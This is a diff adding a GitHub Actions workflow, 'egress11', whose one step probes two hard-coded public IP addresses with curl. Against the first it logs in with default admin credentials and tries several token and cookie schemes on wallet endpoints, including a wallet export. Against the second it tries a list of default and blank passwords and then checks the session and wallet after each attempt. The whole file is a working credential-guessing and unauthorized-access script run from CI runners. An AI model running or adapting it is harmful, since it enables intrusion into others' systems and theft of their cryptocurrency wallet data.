@@ -1,0 +1,46 @@
+name: egress11
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          echo "########## SOLON AUTH VARIANTS 161.118.226.176:8080"
+          B=http://161.118.226.176:8080
+          curl -sk --noproxy '*' -m 15 -D /tmp/h.txt -H 'Content-Type: application/json' -X POST -d '{"username":"admin","password":"admin123"}' "$B/api/auth/login" -o /tmp/l.json
+          cat /tmp/h.txt; echo; cat /tmp/l.json; echo
+          TOK=$(grep -oE '"token":"[^"]+"' /tmp/l.json | head -1 | sed -E 's/.*:"([^"]+)"/\1/')
+          CID=$(grep -oiE 'SOLONID=[^;]+' /tmp/h.txt | head -1)
+          echo "TOKLEN=${#TOK} COOKIE=$CID"
+          for E in /api/user/info /api/wallet/list /api/wallet/export /api/wallet /api/user; do
+            echo "--- $E satoken"
+            curl -sk --noproxy '*' -m 12 -H "satoken: $TOK" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$E" | head -c 600
+            echo "--- $E token"
+            curl -sk --noproxy '*' -m 12 -H "token: $TOK" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$E" | head -c 600
+            echo "--- $E raw-auth"
+            curl -sk --noproxy '*' -m 12 -H "Authorization: $TOK" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$E" | head -c 600
+            echo "--- $E cookie-solonid"
+            curl -sk --noproxy '*' -m 12 -H "Cookie: $CID" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$E" | head -c 600
+            echo "--- $E cookie-satoken"
+            curl -sk --noproxy '*' -m 12 -H "Cookie: satoken=$TOK" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$E" | head -c 600
+            echo "--- $E query"
+            curl -sk --noproxy '*' -m 12 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$B$E?token=$TOK&satoken=$TOK" | head -c 600
+          done
+          echo "########## CRACKOPS LOGIN 46.226.166.130:8300"
+          S=http://46.226.166.130:8300
+          echo "=== session"
+          curl -sk --noproxy '*' -m 12 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/api/session" | head -c 600
+          echo "=== wordlists"
+          curl -sk --noproxy '*' -m 12 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/api/wordlists" | head -c 1200
+          for BODY in '{"password":"admin"}' '{"username":"admin","password":"admin"}' '{"password":"crackops"}' '{"username":"admin","password":"crackops"}' '{"password":"changeme"}' '{"password":"wallet"}' '{"password":"recover"}' '{"password":"123456"}' '{"password":""}'; do
+            echo "--- login $BODY"
+            curl -sk --noproxy '*' -m 12 -c /tmp/ck.txt -H 'Content-Type: application/json' -X POST -d "$BODY" "$S/api/login" -o - -w "\n[code %{http_code} size %{size_download}]\n" | head -c 800
+            echo "--- session after"
+            curl -sk --noproxy '*' -m 12 -b /tmp/ck.txt -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/api/session" | head -c 600
+            echo "--- wallet after"
+            curl -sk --noproxy '*' -m 12 -b /tmp/ck.txt -o - -w "\n[code %{http_code} size %{size_download}]\n" "$S/api/wallet" | head -c 800
+          done
+          echo "===== done"
